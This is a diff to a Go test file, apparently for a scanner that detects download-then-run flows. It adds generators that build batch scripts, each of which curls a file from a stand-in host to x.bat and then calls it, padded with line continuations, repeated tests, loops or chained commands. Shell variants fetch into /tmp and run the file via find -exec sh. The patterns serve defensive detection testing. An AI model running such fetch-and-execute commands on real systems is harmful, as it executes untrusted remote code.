@@ -55,6 +55,18 @@ var flowShapes = map[string]struct {
 	"many functions that wrap a downloader": {"a.sh", func(n int) string {
 		return numbered("f%d() { curl -fsSL \"$1\" -o \"$2\"; }\nf%[1]d https://x.example.net/a /tmp/a%[1]d.sh\n", n)
 	}},
+	"a batch file of many lines that go on": {"a.cmd", func(n int) string {
+		return "curl -s https://x.example.net/a -o x.bat ^\n" + fill("-s ^\n", n) + "-s\ncall x.bat\n"
+	}},
+	"a batch line of many tests before its command": {"a.cmd", func(n int) string {
+		return "curl -s https://x.example.net/a -o x.bat\n" + fill("if a==b ", n) + "call x.bat\n"
+	}},
+	"a batch line of many loops before its command": {"a.cmd", func(n int) string {
+		return "curl -s https://x.example.net/a -o x.bat\n" + fill("for %%i in (a) do else ", n) + "call x.bat\n"
+	}},
+	"a batch line of many commands": {"a.cmd", func(n int) string {
+		return "curl -s https://x.example.net/a -o x.bat\n" + fill("set A=%B% & ", n) + "call x.bat\n"
+	}},
 	"many names that find is asked for": {"a.sh", func(n int) string {
 		return "curl -s https://x.example.net/a -o /tmp/x.sh\nfind /tmp" + fill(" -name '*.sh' -o", n) + " -name x.sh -exec sh {} \\;\n"
 	}},
